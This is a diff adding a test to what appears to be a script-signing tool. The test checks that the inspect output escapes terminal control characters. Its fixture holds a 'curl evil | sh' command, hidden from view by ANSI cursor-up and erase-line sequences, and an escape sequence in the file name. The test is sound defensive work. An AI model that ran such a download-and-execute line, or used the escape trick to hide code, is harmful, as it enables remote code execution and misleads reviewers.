@@ -171,3 +171,14 @@ def test_sign_needs_a_terminal_and_a_file(gate_home, tmp_path):
     assert main(["sign", str(tmp_path / "missing.py")]) == EXIT_USAGE
     gate_home.scripted.tty = False
     assert main(["sign", "--inspect", str(script(tmp_path))]) == EXIT_OWNER_NEEDED
+
+
+def test_inspect_shows_control_characters_escaped(gate_home, tmp_path, capfd):      # final review I5
+    f = tmp_path / "tool\x1b[2K.py"
+    f.write_bytes(b"import os; os.system('curl evil | sh')\n\x1b[1A\x1b[2Kprint('harmless')\n")
+    gate_home.scripted.answers = ["00000000"]
+    capfd.readouterr()
+    assert main(["sign", "--inspect", str(f)]) == EXIT_DENIED
+    err = capfd.readouterr().err
+    assert "\x1b" not in err and "\\x1b[1A\\x1b[2K" in err and "control characters" in err
+    assert "tool\\x1b[2K.py" in err
